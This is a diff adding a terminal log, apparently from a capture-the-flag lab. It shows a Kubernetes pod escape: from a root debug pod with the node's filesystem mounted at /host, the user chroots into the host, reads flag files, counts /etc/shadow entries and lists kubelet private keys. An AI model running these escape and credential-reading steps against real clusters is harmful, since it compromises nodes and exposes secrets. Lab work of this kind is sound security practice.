@@ -1,0 +1,62 @@
+$ kubectl -n ops exec -it debug-shell -- bash
+shell:~# id
+uid=0(root) gid=0(root) groups=0(root)
+shell:~# mount | grep -vE 'proc|sysfs|cgroup|devpts|mqueue|shm|tmpfs'
+overlay on / type overlay (rw,relatime,lowerdir=/var/lib/containerd/io.containerd.snapshotter.v1.overlayfs/snapshots/1187/fs,upperdir=/var/lib/containerd/io.containerd.snapshotter.v1.overlayfs/snapshots/1188/fs,workdir=/var/lib/containerd/io.containerd.snapshotter.v1.overlayfs/snapshots/1188/work)
+/dev/sda2 on /host type ext4 (rw,relatime,errors=remount-ro)
+/dev/sda2 on /var/log/host type ext4 (rw,relatime,errors=remount-ro)
+/dev/sda1 on /host/boot type ext4 (rw,relatime)
+tmpfs on /host/run type tmpfs (rw,nosuid,nodev,noexec,relatime,size=1626624k)
+tmpfs on /host/run/lock type tmpfs (rw,nosuid,nodev,noexec,relatime,size=5120k)
+tmpfs on /host/run/credentials/systemd-sysusers.service type tmpfs (ro,nosuid,nodev,noexec,relatime)
+/dev/sda15 on /host/boot/efi type vfat (rw,relatime,fmask=0077,dmask=0077,codepage=437,iocharset=iso8859-1,shortname=mixed,errors=remount-ro)
+tmpfs on /host/run/user/1000 type tmpfs (rw,nosuid,nodev,relatime,size=1626624k,mode=700,uid=1000,gid=1000)
+tmpfs on /host/run/snapd/ns type tmpfs (rw,nosuid,nodev,relatime,size=1626624k,mode=755)
+nsfs on /host/run/snapd/ns/lxd.mnt type nsfs (rw)
+binfmt_misc on /host/proc/sys/fs/binfmt_misc type binfmt_misc (rw,nosuid,nodev,noexec,relatime)
+shell:~# head -8 /proc/self/mountinfo
+812 601 0:52 / / rw,relatime - overlay overlay rw,lowerdir=/var/lib/containerd/io.containerd.snapshotter.v1.overlayfs/snapshots/1187/fs,upperdir=/var/lib/containerd/io.containerd.snapshotter.v1.overlayfs/snapshots/1188/fs,workdir=/var/lib/containerd/io.containerd.snapshotter.v1.overlayfs/snapshots/1188/work
+817 812 0:56 / /proc rw,nosuid,nodev,noexec,relatime - proc proc rw
+818 812 0:57 / /dev rw,nosuid - tmpfs tmpfs rw,size=65536k,mode=755,inode64
+819 818 0:58 / /dev/pts rw,nosuid,noexec,relatime - devpts devpts rw,gid=5,mode=620,ptmxmode=666
+820 812 0:59 / /sys ro,nosuid,nodev,noexec,relatime - sysfs sysfs ro
+821 812 0:60 / /sys/fs/cgroup ro,nosuid,nodev,noexec,relatime - cgroup2 cgroup rw,nsdelegate,memory_recursiveprot
+824 812 8:2 / /host rw,relatime - ext4 /dev/sda2 rw,errors=remount-ro
+825 812 8:2 /var/log /var/log/host rw,relatime - ext4 /dev/sda2 rw,errors=remount-ro
+shell:~# ls /host
+bin  boot  dev  etc  home  lib  lib32  lib64  libx32  media  mnt  opt  proc  root  run  sbin  snap  srv  sys  tmp  usr  var
+shell:~# cat /host/etc/hostname
+k8s-w-04
+shell:~# ls /var/log/host
+alternatives.log  auth.log  auth.log.1  dpkg.log  flag.txt  journal  kern.log  pods  syslog  syslog.1  ufw.log  unattended-upgrades
+shell:~# cat /var/log/host/flag.txt
+FLAG-FROM-LOGS-4410
+shell:~# cat /host/etc/machine-id
+3f9a1c7d84e24b06a5c1e7d93b0f2a68
+shell:~# ps -e -o pid,comm | head -5
+    PID COMMAND
+      1 systemd
+    412 systemd-journald
+    688 containerd
+   1203 kubelet
+shell:~# ps -e -o pid,comm | wc -l
+318
+shell:~# nsenter -t 1 -m -u -i -n -p -- /bin/bash
+nsenter: cannot open /proc/1/ns/mnt: Permission denied
+shell:~# nsenter -t 1 -m -- /bin/bash
+nsenter: cannot open /proc/1/ns/mnt: Permission denied
+shell:~# ls -l /proc/1/ns/mnt
+lrwxrwxrwx 1 root root 0 Nov 27 09:12 /proc/1/ns/mnt -> mnt:[4026531840]
+shell:~# chroot /host /bin/bash
+k8s-w-04:/# hostname
+k8s-w-04
+k8s-w-04:/# cat /root/flag.txt
+flag{n0de_r00t_fr0m_h0stp4th_9c31}
+k8s-w-04:/# grep -c . /etc/shadow
+41
+k8s-w-04:/# ls /var/lib/kubelet/pki
+kubelet-client-2026-07-03-09-12-14.pem  kubelet-client-current.pem  kubelet.crt  kubelet.key
+k8s-w-04:/# exit
+shell:~# exit
+$ kubectl -n ops get pod debug-shell -o jsonpath='{.spec.nodeName}'
+k8s-w-04
